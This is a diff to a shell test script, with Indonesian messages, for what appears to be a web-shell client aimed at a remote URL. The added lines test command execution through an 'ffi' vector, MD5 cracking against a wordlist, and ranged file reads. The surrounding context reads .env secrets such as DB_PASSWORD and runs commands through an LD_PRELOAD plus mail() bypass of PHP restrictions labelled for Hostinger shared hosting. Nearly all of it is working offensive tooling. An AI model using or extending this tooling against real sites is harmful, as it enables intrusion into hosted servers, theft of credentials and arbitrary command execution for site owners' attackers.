@@ -90,6 +90,16 @@ OUT=$($CLIENT -u "$URL" ls "$ROOT/tmp"); echo "$OUT" | grep -q note.txt && pass 
 printf 'DB_PASSWORD=rahasia\nAPP_KEY=base64:abc\n' > "$ROOT/tmp/.env"
 OUT=$($CLIENT -u "$URL" find "$ROOT/tmp"); echo "$OUT" | grep -q 'DB_PASSWORD' && pass "find membaca .env" || fail "find tidak menemukan .env: $OUT"
 
+say "3b. vektor tambahan: ffi, hash, read range"
+OUT=$($CLIENT -u "$URL" ffi "id"); [ -n "$OUT" ] && echo "ffi -> $OUT"
+printf 'admin\nletmein\ns3cret\n' > "$ROOT/tmp/wl.txt"
+H=$(printf 'letmein' | md5sum | cut -d' ' -f1)
+OUT=$($CLIENT -u "$URL" hash "$H" --data "$ROOT/tmp/wl.txt")
+[ "$OUT" = "[found] letmein" ] && pass "hash crack md5" || fail "hash: $OUT"
+printf 'abcdefghij' > "$ROOT/tmp/r.txt"
+OUT=$($CLIENT -u "$URL" read "$ROOT/tmp/r.txt" --range 2:4)
+[ "$OUT" = "cdef" ] && pass "read offset:length" || fail "range: $OUT"
+
 say "4. bypass LD_PRELOAD + mail() (profil Hostinger)"
 $CLIENT -u "$URL" bypass "id > $ROOT/tmp/bypass-proof.txt" --data bypass.so >/dev/null
 sleep 1
